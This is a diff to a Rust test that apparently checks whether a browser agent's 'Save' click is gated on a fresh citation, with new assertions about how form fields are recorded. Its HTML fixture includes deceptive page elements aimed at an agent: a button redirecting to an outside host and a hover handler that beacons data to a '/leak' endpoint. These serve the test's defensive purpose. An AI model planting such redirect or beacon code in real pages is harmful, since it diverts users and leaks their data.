@@ -429,7 +429,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let long = "x".repeat(101);
     let clipped = format!("{}…", &long[..99]);
     let html = format!(
-        r#"<form method="post">Refundable until one week before arrival<button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
+        r#"<form method="post">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'">Hover</button></form>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
         <form><x-terms name="refund"></x-terms><button>Custom</button></form>
@@ -512,6 +512,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         if use_original && name == "Save" {
             result.unwrap();
             assert_eq!(audit["gate"]["standing"], revision);
+            let fields = judge.last_action()["fields"].to_string();
+            assert!(
+                fields.contains("Deadline") && fields.contains("empty"),
+                "{fields}"
+            );
+            assert!(
+                fields.contains("Strict") && fields.contains("strict"),
+                "{fields}"
+            );
+            assert!(!fields.contains('7'), "{fields}");
         } else {
             assert_eq!(result.unwrap_err().code, "confirm_stale");
         }
